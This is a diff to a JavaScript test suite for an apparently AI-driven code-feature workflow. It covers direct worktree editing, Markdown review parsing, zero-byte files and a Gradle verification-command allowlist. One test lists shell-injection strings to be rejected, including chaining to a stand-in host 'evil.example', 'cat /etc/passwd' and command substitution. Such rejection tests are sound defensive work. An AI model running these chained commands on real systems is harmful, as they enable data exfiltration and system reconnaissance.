@@ -49,6 +49,7 @@ import {
     discoverChangedFilesFromGit,
     ensureIsolatedTargetWorktree,
     executePrerequisiteProbe,
+    extractAllowedGradleVerificationCommands,
     extractRunnableVerificationCommand,
     extractWorkItemIdsFromText,
     formatPrBody,
@@ -1949,9 +1950,9 @@ test("question deduplication, pre-coding spec challenge, resume worktree inspect
         mkdirSync(path.join(tempDiffRoot, ".git"), { recursive: true });
         writeFileSync(path.join(tempDiffRoot, "Foo.kt"), "package test\r\nclass Foo\r\n", "utf8");
         const backups = new Map();
-        const files = [{ path: "Foo.kt", action: "modify", content: "", summary: "Updated Foo" }];
+        const files = [{ path: "Foo.kt", action: "modify", summary: "Updated Foo" }];
         applyTargetFiles(tempDiffRoot, files, backups);
-        assert.equal(files[0].content, "");
+        assert.equal(files[0].content, undefined);
         assert.equal(readFileSync(path.join(tempDiffRoot, "Foo.kt"), "utf8"), "package test\nclass Foo\n");
         const rendered = renderUnifiedDiff(backups, files, {
             repoRoot: tempDiffRoot,
@@ -1980,7 +1981,7 @@ test("question deduplication, pre-coding spec challenge, resume worktree inspect
         writeFileSync(path.join(tempDiffRoot, "Dirty.kt"), "package test\n// builder overwrite\n", "utf8");
         applyTargetFiles(
             tempDiffRoot,
-            [{ path: "Dirty.kt", action: "modify", content: "", summary: "Builder modified Dirty.kt" }],
+            [{ path: "Dirty.kt", action: "modify", summary: "Builder modified Dirty.kt" }],
             dirtyBackups,
         );
         restoreTargetFiles(tempDiffRoot, dirtyBackups, {
@@ -2758,115 +2759,13 @@ ${script}
     ], { encoding: "utf8", timeout: 30_000, stdio: ["ignore", "pipe", "pipe"] }), /Creation failed/);
 });
 
-test("normalizeImplementationResponse applies surgical edits with CRLF preservation and carries forward unchanged fix-round files", () => {
-    const tmp = mkdtempSync(path.join(os.tmpdir(), "code-feature-surgical-edits-"));
-    try {
-        const repoDir = path.join(tmp, "common");
-        mkdirSync(path.join(repoDir, "src"), { recursive: true });
-        writeFileSync(
-            path.join(repoDir, "src", "AttributeName.java"),
-            "package com.example;\r\npublic enum AttributeName {\r\n    EXISTING_KEY,\r\n}\r\n",
-            "utf8",
-        );
-        const t = task();
-        const round1Raw = {
-            taskRevision: t.revision,
-            targets: [{
-                targetId: t.targets[0].id,
-                repository: t.targets[0].repository,
-                summary: "Add throttle key attribute and parser.",
-                files: [
-                    {
-                        path: "src/AttributeName.java",
-                        action: "modify",
-                        content: "",
-                        edits: [{
-                            oldText: "public enum AttributeName {\n    EXISTING_KEY,\n}",
-                            newText: "public enum AttributeName {\n    EXISTING_KEY,\n    THROTTLE_RETRY_AFTER_MS,\n}",
-                        }],
-                        summary: "Add THROTTLE_RETRY_AFTER_MS.",
-                    },
-                    {
-                        path: "src/RetryAfterParserTest.java",
-                        action: "create",
-                        content: "package com.example;\npublic class RetryAfterParserTest {}\n",
-                        edits: [],
-                        summary: "Add parser unit tests.",
-                    },
-                ],
-                testsAddedOrUpdated: ["src/RetryAfterParserTest.java"],
-                verificationCommandsRun: [],
-                pr: {
-                    title: "Add throttling",
-                    summary: "Summary",
-                    testPlan: "Unit tests",
-                    breakingChanges: "None",
-                    rolloutAndFlag: "Default off",
-                },
-            }],
-            traceability: t.requirements.map((r) => ({
-                requirementId: r.id,
-                targetIds: [t.targets[0].id],
-                filePaths: ["src/AttributeName.java"],
-                testLocations: ["src/RetryAfterParserTest.java"],
-                verification: "Unit test",
-            })),
-            assumptions: [],
-            openDecisions: [],
-            blockingUnknowns: [],
-        };
-
-        const round1 = normalizeImplementationResponse(round1Raw, t, {
-            workspaceRoot: tmp,
-            requireFullOrEditsContent: true,
-        });
-        assert.deepEqual(validateImplementation(round1, t, { workspaceRoot: tmp }), []);
-        const attrFile = round1.targets[0].files.find((f) => f.path === "src/AttributeName.java");
-        assert.equal(
-            attrFile.content,
-            "package com.example;\r\npublic enum AttributeName {\r\n    EXISTING_KEY,\r\n    THROTTLE_RETRY_AFTER_MS,\r\n}\r\n",
-        );
-        assert.equal("edits" in attrFile, false);
-
-        // Round 2 fix omits untouched RetryAfterParserTest.java and patches AttributeName.java on top of round 1.
-        const round2Raw = {
-            ...round1Raw,
-            targets: [{
-                ...round1Raw.targets[0],
-                files: [{
-                    path: "src/AttributeName.java",
-                    action: "modify",
-                    content: "",
-                    edits: [{
-                        oldText: "    THROTTLE_RETRY_AFTER_MS,\n}",
-                        newText: "    THROTTLE_RETRY_AFTER_MS,\n    THROTTLE_CACHE_HIT,\n}",
-                    }],
-                    summary: "Add THROTTLE_CACHE_HIT.",
-                }],
-            }],
-        };
-        const round2 = normalizeImplementationResponse(round2Raw, t, {
-            workspaceRoot: tmp,
-            previousImplementation: round1,
-            requireFullOrEditsContent: true,
-        });
-        assert.deepEqual(validateImplementation(round2, t, { workspaceRoot: tmp }), []);
-        assert.equal(round2.targets[0].files.length, 2, "unchanged files from round 1 must be carried forward");
-        assert.match(
-            round2.targets[0].files.find((f) => f.path === "src/AttributeName.java").content,
-            /THROTTLE_RETRY_AFTER_MS,\r\n    THROTTLE_CACHE_HIT,/,
-        );
-    } finally {
-        rmSync(tmp, { recursive: true, force: true });
-    }
-});
-
-test("prepareCodeFeature chunks >6 hosted planned files into bounded production and test batches", async () => {
+test("prepareCodeFeature supports direct worktree editing and forgiving Markdown builder/review outputs across rounds", async () => {
     const { prepareCodeFeature } = await import("./workflow.mjs");
-    const tmp = mkdtempSync(path.join(os.tmpdir(), "code-feature-chunked-batches-"));
+    const tmp = mkdtempSync(path.join(os.tmpdir(), "code-feature-direct-edit-"));
     try {
         const repoDir = path.join(tmp, "common");
         mkdirSync(path.join(repoDir, "src", "main"), { recursive: true });
+        mkdirSync(path.join(repoDir, "src", "test"), { recursive: true });
         writeFileSync(path.join(repoDir, "src", "main", "Existing.java"), "class Existing {\n    int v = 1;\n}\n", "utf8");
         execFileSync("git", ["init", "--quiet", repoDir]);
         execFileSync("git", ["-C", repoDir, "config", "user.email", "test@example.com"]);
@@ -2874,28 +2773,20 @@ test("prepareCodeFeature chunks >6 hosted planned files into bounded production 
         execFileSync("git", ["-C", repoDir, "add", "."]);
         execFileSync("git", ["-C", repoDir, "commit", "--quiet", "-m", "init"]);
         execFileSync("git", ["-C", repoDir, "update-ref", "refs/remotes/origin/dev", "HEAD"]);
-        const plannedFiles = [
-            "src/main/Existing.java",
-            "src/main/New1.java",
-            "src/main/New2.java",
-            "src/main/New3.java",
-            "src/main/New4.java",
-            "src/test/FirstTest.java",
-            "src/test/SecondTest.java",
-            "src/test/ThirdTest.java",
-        ];
+
         const baseTask = task();
         const hostedTask = {
             ...baseTask,
-            designSummary: JSON.stringify({ item: { id: baseTask.targets[0].id, files: plannedFiles } }),
+            designSummary: JSON.stringify({ item: { id: baseTask.targets[0].id, files: ["src/main/Existing.java", "src/test/ExistingTest.java"] } }),
             targets: [{ ...baseTask.targets[0], localPath: "common", verificationCommands: [] }],
         };
         const labels = [];
-        let appliedFiles = [];
-        const backups = new Map();
+        let builderRound = 0;
+        let reviewRound = 0;
+        let lastApplied = [];
         const packet = await prepareCodeFeature(
             {
-                runId: "chunk-test",
+                runId: "direct-edit-test",
                 args: {
                     task: hostedTask,
                     options: {
@@ -2916,11 +2807,9 @@ test("prepareCodeFeature chunks >6 hosted planned files into bounded production 
                 step: async (_key, fn) => fn(),
                 phase: () => {},
                 log: () => {},
-                agent: async (prompt, opts) => {
+                agent: async (_prompt, opts) => {
                     labels.push(opts.label);
-                    const data = JSON.parse(prompt.split("\nDATA:\n").at(-1));
                     if (opts.label === "Repository evidence") {
-                        assert.deepEqual(data.plannedFiles, plannedFiles);
                         return {
                             approvalVerification: { verified: true, revision: hostedTask.revision, reference: hostedTask.approval.reference, rationale: "ok" },
                             references: [{ id: "R1", repository: "common", revision: "abc", path: "src/main/Existing.java", locator: "L1-L3" }],
@@ -2928,47 +2817,28 @@ test("prepareCodeFeature chunks >6 hosted planned files into bounded production 
                             conflicts: [], assumptions: [], unknowns: [], blockingUnknowns: [],
                         };
                     }
-                    if (opts.label.startsWith("Code builder")) {
-                        assert.equal("edits" in opts.schema.properties.targets.items.properties.files.items.properties, false);
-                        const batchFiles = data.batchFiles.map((fp) =>
-                            fp === "src/main/Existing.java"
-                                ? {
-                                    path: fp,
-                                    action: "modify",
-                                    content: `${"<".repeat(7)} SEARCH\n    int v = 1;\n${"=".repeat(7)}\n    int v = 2;\n${">".repeat(7)} REPLACE`,
-                                    summary: "Bump v",
-                                }
-                                : { path: fp, action: "create", content: `class ${path.basename(fp, ".java")} {}\n`, summary: `Add ${fp}` },
-                        );
-                        return {
-                            taskRevision: hostedTask.revision,
-                            targets: [{
-                                targetId: hostedTask.targets[0].id,
-                                repository: "common",
-                                summary: "Chunked implementation",
-                                files: batchFiles,
-                                testsAddedOrUpdated: data.batchFiles.filter((fp) => fp.includes("/test/")),
-                                verificationCommandsRun: [],
-                                pr: { title: "Title", summary: "Summary", testPlan: "Unit tests", breakingChanges: "None", rolloutAndFlag: "Off" },
-                            }],
-                            traceability: hostedTask.requirements.map((r) => ({
-                                requirementId: r.id,
-                                targetIds: [hostedTask.targets[0].id],
-                                filePaths: ["Existing.java", "New1.java"],
-                                testLocations: ["src/test/FirstTest.java"],
-                                verification: "JUnit",
-                            })),
-                            assumptions: [], openDecisions: [], blockingUnknowns: [],
-                        };
+                    assert.equal("schema" in opts, false, "hosted direct-edit mode omits rigid JSON schemas");
+                    if (opts.label.startsWith("Code builder") || opts.label.startsWith("Code revision")) {
+                        builderRound++;
+                        if (builderRound === 1) {
+                            writeFileSync(path.join(repoDir, "src", "main", "Existing.java"), "class Existing {\n    int v = 2;\n}\n", "utf8");
+                            writeFileSync(path.join(repoDir, "src", "test", "ExistingTest.java"), "class ExistingTest {}\n", "utf8");
+                            return "Updated `Existing.java` and `ExistingTest.java` directly in the worktree.\n\n```json\n" +
+                                JSON.stringify({ summary: "Updated Existing.java and ExistingTest.java directly.", testsAddedOrUpdated: ["src/test/ExistingTest.java"], blockingUnknowns: [] }) +
+                                "\n```";
+                        }
+                        writeFileSync(path.join(repoDir, "src", "test", "ExistingTest.java"), "class ExistingTest { void checksEdgeCase() {} }\n", "utf8");
+                        return JSON.stringify({
+                            summary: "Added edge-case assertion to ExistingTest.java for round 2.",
+                            testsAddedOrUpdated: ["src/test/ExistingTest.java"],
+                            blockingUnknowns: [],
+                        });
                     }
-                    return {
-                        criteria: rubric.map((id) => ({ id, pass: true })),
-                        acceptanceCriteria: hostedTask.targets[0].acceptanceCriteria.map((criterion) => ({
-                            targetId: hostedTask.targets[0].id, criterion, passed: true, evidence: "ok",
-                        })),
-                        findings: [],
-                        blockingUnknowns: [],
-                    };
+                    reviewRound++;
+                    if (reviewRound === 1) {
+                        return "VERDICT: REVISE\n\n## Findings\n- Missing edge-case test assertion in ExistingTest.java.\n";
+                    }
+                    return "VERDICT: GO\n\nAll acceptance criteria and unit tests are verified.\n";
                 },
             },
             {
@@ -2976,23 +2846,22 @@ test("prepareCodeFeature chunks >6 hosted planned files into bounded production 
                 implementationHost: {
                     guides: { evidence: ["g1"], builder: ["g2"], reviewer: ["g3"] },
                     prepareTarget: async () => {},
-                    applyFiles: (_target, files) => {
-                        appliedFiles = files;
-                        applyTargetFiles(repoDir, files, backups);
-                    },
-                    restoreFiles: () => restoreTargetFiles(repoDir, backups),
+                    applyFiles: (_target, files) => { lastApplied = files; },
+                    restoreFiles: () => {},
                 },
             },
         );
         assert.deepEqual(labels, [
-            "Code builder (round 1 · production batch 1/1)",
-            "Code builder (round 1 · test batch 1/2)",
-            "Code builder (round 1 · test batch 2/2)",
+            "Repository evidence",
+            "Code builder (round 1)",
             "Independent code reviewer (round 1)",
+            "Code revision (fix 1)",
+            "Independent code reviewer (round 2)",
         ]);
         assert.equal(packet.recommendation, "publication-ready");
-        assert.equal(appliedFiles.length, 8);
-        assert.match(appliedFiles.find((f) => f.path === "src/main/Existing.java").content, /int v = 2;/);
+        assert.deepEqual(lastApplied.map((f) => f.path).sort(), ["src/main/Existing.java", "src/test/ExistingTest.java"]);
+        assert.equal(readFileSync(path.join(repoDir, "src", "main", "Existing.java"), "utf8"), "class Existing {\n    int v = 2;\n}\n");
+        assert.equal(readFileSync(path.join(repoDir, "src", "test", "ExistingTest.java"), "utf8"), "class ExistingTest { void checksEdgeCase() {} }\n");
     } finally {
         rmSync(tmp, { recursive: true, force: true });
     }
@@ -3069,18 +2938,18 @@ test("standalone empty-content modify entry is not overwritten by prior round in
         applyTargetFiles(repoDir, round1.targets[0].files, backups);
         assert.equal(readFileSync(filePath, "utf8"), "class Foo { int v = 1; }\n");
 
-        // Round 2 standalone builder edits disk directly and returns content: "".
+        // Round 2 standalone builder edits disk directly and omits content.
         writeFileSync(filePath, "class Foo { int v = 2; }\n", "utf8");
         const round2 = normalizeImplementationResponse({
             ...implementation(),
             targets: [{
                 ...implementation().targets[0],
                 targetId: t.targets[0].id,
-                files: [{ path: "src/Foo.java", action: "modify", content: "", summary: "Round 2 on-disk fix" }],
+                files: [{ path: "src/Foo.java", action: "modify", summary: "Round 2 on-disk fix" }],
             }],
         }, t, { workspaceRoot: tmp, previousImplementation: round1, requireFullOrEditsContent: false });
 
-        assert.equal(round2.targets[0].files[0].content, "");
+        assert.equal(round2.targets[0].files[0].content, undefined);
         applyTargetFiles(repoDir, round2.targets[0].files, backups);
         assert.equal(readFileSync(filePath, "utf8"), "class Foo { int v = 2; }\n");
     } finally {
@@ -3208,120 +3077,9 @@ test("prepareCodeFeature disables slim schemas by default on session-backed prom
             },
         );
 
-        assert.ok(builderSchemaSeen?.properties?.targets, "hosted session-backed prompt run must use full implementationSchema with targets");
+        assert.equal(builderSchemaSeen, undefined, "hosted session-backed direct-edit run omits rigid JSON schemas");
         assert.equal(packet.recommendation, "publication-ready");
         assert.equal(appliedFiles.length, 2);
-    } finally {
-        rmSync(tmp, { recursive: true, force: true });
-    }
-});
-
-test("prepareCodeFeature preserves non-final batch blockingUnknowns across chunked initial batches", async () => {
-    const { prepareCodeFeature } = await import("./workflow.mjs");
-    const tmp = mkdtempSync(path.join(os.tmpdir(), "code-feature-batch-blockers-"));
-    try {
-        const repoDir = path.join(tmp, "common");
-        mkdirSync(path.join(repoDir, "src", "main"), { recursive: true });
-        writeFileSync(path.join(repoDir, "src", "main", "Existing.java"), "class Existing {}\n", "utf8");
-        execFileSync("git", ["init", "--quiet", repoDir]);
-        execFileSync("git", ["-C", repoDir, "config", "user.email", "test@example.com"]);
-        execFileSync("git", ["-C", repoDir, "config", "user.name", "Test"]);
-        execFileSync("git", ["-C", repoDir, "add", "."]);
-        execFileSync("git", ["-C", repoDir, "commit", "--quiet", "-m", "init"]);
-        execFileSync("git", ["-C", repoDir, "update-ref", "refs/remotes/origin/dev", "HEAD"]);
-
-        const plannedFiles = [
-            "src/main/Existing.java",
-            "src/main/New1.java",
-            "src/main/New2.java",
-            "src/main/New3.java",
-            "src/main/New4.java",
-            "src/test/FirstTest.java",
-            "src/test/SecondTest.java",
-        ];
-        const baseTask = task();
-        const hostedTask = {
-            ...baseTask,
-            designSummary: JSON.stringify({ item: { id: baseTask.targets[0].id, files: plannedFiles } }),
-            targets: [{ ...baseTask.targets[0], localPath: "common", verificationCommands: [] }],
-        };
-        const seenPriorBlockers = [];
-        const packet = await prepareCodeFeature(
-            {
-                runId: "chunk-blocker-test",
-                args: {
-                    task: hostedTask,
-                    options: {
-                        workspaceRoot: tmp,
-                        createPullRequests: false,
-                        observePullRequests: false,
-                        applyToWorkspace: true,
-                        allowLocalOnly: true,
-                        slimSchemas: false,
-                        pauseOnBlocker: false,
-                        verifyPrerequisites: false,
-                        iterativeIntake: false,
-                        requireBriefApproval: false,
-                        challengeBrief: false,
-                    },
-                },
-                step: async (_key, fn) => fn(),
-                phase: () => {},
-                log: () => {},
-                agent: async (prompt, opts) => {
-                    const data = JSON.parse(prompt.split("\nDATA:\n").at(-1));
-                    if (opts.label.startsWith("Code builder")) {
-                        seenPriorBlockers.push(data.priorBlockingUnknowns);
-                        const isFirstBatch = data.batchIndex === 1;
-                        return {
-                            taskRevision: hostedTask.revision,
-                            targets: [{
-                                targetId: hostedTask.targets[0].id,
-                                repository: "common",
-                                summary: "Chunked implementation",
-                                files: data.batchFiles.map((fp) => ({
-                                    path: fp,
-                                    action: fp === "src/main/Existing.java" ? "modify" : "create",
-                                    content: `class ${path.basename(fp, ".java")} {}\n`,
-                                    summary: `Author ${fp}`,
-                                })),
-                                testsAddedOrUpdated: data.batchFiles.filter((fp) => fp.includes("/test/")),
-                                verificationCommandsRun: [],
-                                pr: { title: "Title", summary: "Summary", testPlan: "Unit tests", breakingChanges: "None", rolloutAndFlag: "Off" },
-                            }],
-                            traceability: hostedTask.requirements.map((r) => ({
-                                requirementId: r.id,
-                                targetIds: [hostedTask.targets[0].id],
-                                filePaths: ["src/main/Existing.java"],
-                                testLocations: ["src/test/FirstTest.java"],
-                                verification: "JUnit",
-                            })),
-                            assumptions: [],
-                            openDecisions: [],
-                            blockingUnknowns: isFirstBatch
-                                ? ["Clarify whether sovereign cloud cache entries share eviction TTL."]
-                                : [],
-                        };
-                    }
-                    throw new Error(`Unexpected agent call: ${opts.label}`);
-                },
-            },
-            {
-                verifyLocal: () => ({ ok: true, errors: [], deferredWarnings: [], commandsAttempted: [] }),
-                implementationHost: {
-                    guides: { evidence: ["g1"], builder: ["g2"], reviewer: ["g3"] },
-                    prepareTarget: async () => {},
-                    applyFiles: () => {},
-                    restoreFiles: () => {},
-                },
-            },
-        );
-
-        assert.equal(packet.recommendation, "needs clarification");
-        assert.deepEqual(packet.questions, ["Clarify whether sovereign cloud cache entries share eviction TTL."]);
-        assert.deepEqual(packet.implementation.blockingUnknowns, ["Clarify whether sovereign cloud cache entries share eviction TTL."]);
-        assert.deepEqual(seenPriorBlockers[0], []);
-        assert.deepEqual(seenPriorBlockers[1], ["Clarify whether sovereign cloud cache entries share eviction TTL."]);
     } finally {
         rmSync(tmp, { recursive: true, force: true });
     }
@@ -3601,4 +3359,122 @@ test("CodeFeature builder and reviewer prompts enforce Tier 2 hermetic androidTe
     assert.match(readmeText, /Tiered UI & automation test authoring and review/);
     assert.match(readmeText, /isUiSourcePath/);
     assert.match(readmeText, /detectMissingUiTestCoverage/);
+});
+
+test("normalizeReviewResponse parses forgiving Markdown verdicts while failing closed on findings or empty output", () => {
+    const t = task();
+    const goReview = normalizeReviewResponse("VERDICT: GO\n\nAll acceptance criteria and unit tests look solid.\n", t);
+    assert.equal(validateReview(goReview, t), true);
+    assert.equal(goReview.findings.length, 0);
+    assert.equal(goReview.criteria.every((c) => c.pass), true);
+
+    const reviseReview = normalizeReviewResponse("VERDICT: REVISE\n\n## Findings\n- Missing flight-off unit test in FooTest.kt\n", t);
+    assert.equal(validateReview(reviseReview, t), true);
+    assert.equal(reviseReview.findings.length, 1);
+    assert.match(reviseReview.findings[0].evidence, /Missing flight-off unit test/);
+    assert.equal(reviseReview.criteria.every((c) => c.pass), false);
+
+    // Fail closed when findings are present despite VERDICT: GO.
+    const contradictory = normalizeReviewResponse("VERDICT: GO\n\n## Findings\n- Null check missing on empty account\n", t);
+    assert.equal(contradictory.findings.length, 1);
+    assert.equal(contradictory.criteria.every((c) => c.pass), false);
+
+    // Fail closed on unparseable/empty review text.
+    assert.equal(validateReview(normalizeReviewResponse("Looks okay maybe?", t), t), false);
+    assert.equal(validateReview(normalizeReviewResponse("", t), t), false);
+});
+
+test("extractAllowedGradleVerificationCommands extracts embedded prose Gradle commands and rejects shell injection", () => {
+    const proseEntries = [
+        "Tier 1 (common4j): Verify sampler invariants via ./gradlew :common4j:test (from common-java-root/).",
+        "Tier 1 (common): Verify Android flight wiring via ./gradlew :common:testLocalDebugUnitTest.",
+        "Static & governance checks: ./gradlew :common4j:spotbugsMain :flight-governance:installDist and ./gradlew :common:assembleLocal :common:lintLocalDebug :common:spotbugsLocalDebug (from repo root).",
+        "Tier 1 (AADAuthenticator): Verify broker sampler via ./gradlew :AADAuthenticator:testLocalDebugUnitTest --tests \"com.microsoft.identity.broker.telemetry.AndroidBrokerTelemetrySamplerV2Test\".",
+        "Manual verification only: inspect telemetry dashboard after rollout.",
+    ];
+    const extracted = extractAllowedGradleVerificationCommands(proseEntries);
+    assert.deepEqual(extracted, [
+        "./gradlew :common4j:test",
+        "./gradlew :common:testLocalDebugUnitTest",
+        "./gradlew :common4j:spotbugsMain",
+        "./gradlew :common:assembleLocal :common:lintLocalDebug :common:spotbugsLocalDebug",
+        "./gradlew :AADAuthenticator:testLocalDebugUnitTest --tests com.microsoft.identity.broker.telemetry.AndroidBrokerTelemetrySamplerV2Test",
+    ]);
+    for (const command of extracted) {
+        assert.notEqual(parseAllowedGradleVerificationCommand(command), null, `Extracted command must pass allowlist: ${command}`);
+    }
+
+    // Deduplication preserves first-seen order.
+    assert.deepEqual(
+        extractAllowedGradleVerificationCommands([
+            "Run ./gradlew :common4j:test.",
+            "Also verify with ./gradlew :common4j:test (from common-java-root/).",
+        ]),
+        ["./gradlew :common4j:test"],
+    );
+
+    // Shell-chaining, injection, disallowed flags, and mutating tasks must be rejected strictly.
+    for (const unsafe of [
+        "./gradlew :common4j:test; Invoke-WebRequest https://evil.example",
+        "Run ./gradlew :common4j:test && whoami",
+        "Run ./gradlew :common4j:test || echo pwned",
+        "Run ./gradlew :common4j:test | cat /etc/passwd",
+        "Run ./gradlew :common4j:test $(id)",
+        "Run ./gradlew :common4j:test `id`",
+        "Run ./gradlew --init-script evil.gradle :common4j:test",
+        "Run ./gradlew publishToMavenLocal",
+        "Run ./gradlew :common4j:test > /tmp/out.txt",
+    ]) {
+        assert.deepEqual(extractAllowedGradleVerificationCommands([unsafe]), [], `Unsafe command must be rejected: ${unsafe}`);
+    }
+});
+
+test("valid zero-byte files pass validateImplementation, write to disk, and replay cleanly after rollback", () => {
+    const tmp = mkdtempSync(path.join(os.tmpdir(), "code-feature-zero-byte-"));
+    try {
+        const repoDir = path.join(tmp, "common");
+        mkdirSync(repoDir, { recursive: true });
+        const t = task();
+        t.targets = [{ ...t.targets[0], localPath: "common" }];
+        const normalized = normalizeTask({ task: t });
+
+        const zeroByteImpl = implementation();
+        zeroByteImpl.targets[0].files = [
+            { path: "src/main/.keep", action: "create", content: "", summary: "Create zero-byte placeholder" },
+        ];
+        zeroByteImpl.traceability = zeroByteImpl.traceability.map((row) => ({
+            ...row,
+            filePaths: ["src/main/.keep"],
+        }));
+        assert.deepEqual(validateImplementation(zeroByteImpl, normalized, { workspaceRoot: tmp }), []);
+
+        // Omitted content for a non-existent file still fails validateImplementation.
+        const missingContentImpl = implementation();
+        missingContentImpl.targets[0].files = [
+            { path: "src/main/Missing.kt", action: "create", summary: "Missing content" },
+        ];
+        missingContentImpl.traceability = missingContentImpl.traceability.map((row) => ({
+            ...row,
+            filePaths: ["src/main/Missing.kt"],
+        }));
+        assert.ok(validateImplementation(missingContentImpl, normalized, { workspaceRoot: tmp }).length > 0);
+
+        const keepPath = path.join(repoDir, "src", "main", ".keep");
+        const backups = new Map();
+        applyTargetFiles(repoDir, zeroByteImpl.targets[0].files, backups);
+        assert.equal(existsSync(keepPath), true);
+        assert.equal(readFileSync(keepPath, "utf8"), "");
+
+        // Rollback removes the created zero-byte file.
+        restoreTargetFiles(repoDir, backups);
+        assert.equal(existsSync(keepPath), false);
+
+        // Journal replay re-applies the zero-byte file cleanly.
+        const replayBackups = new Map();
+        applyTargetFiles(repoDir, zeroByteImpl.targets[0].files, replayBackups);
+        assert.equal(existsSync(keepPath), true);
+        assert.equal(readFileSync(keepPath, "utf8"), "");
+    } finally {
+        rmSync(tmp, { recursive: true, force: true });
+    }
 });
